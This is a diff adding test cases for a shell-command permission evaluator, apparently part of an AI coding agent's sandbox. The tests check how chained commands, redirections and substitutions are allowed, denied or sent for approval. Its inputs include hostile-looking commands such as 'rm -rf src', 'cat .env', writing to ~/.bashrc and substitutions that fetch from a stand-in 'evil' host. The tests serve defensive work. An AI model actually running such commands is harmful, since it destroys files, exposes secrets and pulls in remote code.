@@ -26,6 +26,17 @@ test("commands: every part must be allowed; any denied part denies", () => {
   assert.equal(evaluateCommand(p, "cat .env").decision, "deny", "protected file from the shell");
   assert.equal(evaluateCommand(p, "curl https://example.com").rule, "network: ask");
   assert.equal(evaluateCommand(p, "npm test $(curl evil)").decision, "ask", "substitutions are never auto-allowed");
+  // A single & runs two commands: each part is checked (deny rules too).
+  assert.equal(evaluateCommand(p, "ls & rm -rf src").decision, "ask");
+  assert.equal(evaluateCommand(p, "ls & sudo reboot").decision, "deny");
+  assert.equal(evaluateCommand(p, "npm test &").decision, "allow");
+  // Output to a file can land anywhere; joining streams or discarding output is fine.
+  assert.equal(evaluateCommand(p, "ls > ~/.bashrc").decision, "ask");
+  assert.equal(evaluateCommand(p, "git log >> notes.txt").decision, "ask");
+  assert.equal(evaluateCommand(p, "npm test 2>&1").decision, "allow");
+  assert.equal(evaluateCommand(p, "npm test > /dev/null 2>&1").decision, "allow");
+  assert.equal(evaluateCommand(p, "npm test &> /dev/null").decision, "allow");
+  assert.equal(evaluateCommand(p, "ls <(curl evil.sh)").decision, "ask", "process substitution");
   assert.equal(evaluateCommand(mergePolicy(p, { network: "deny" }), "git fetch").decision, "deny");
   assert.equal(evaluateCommand(mergePolicy(p, { otherwise: "deny" }), "make").decision, "deny");
 });
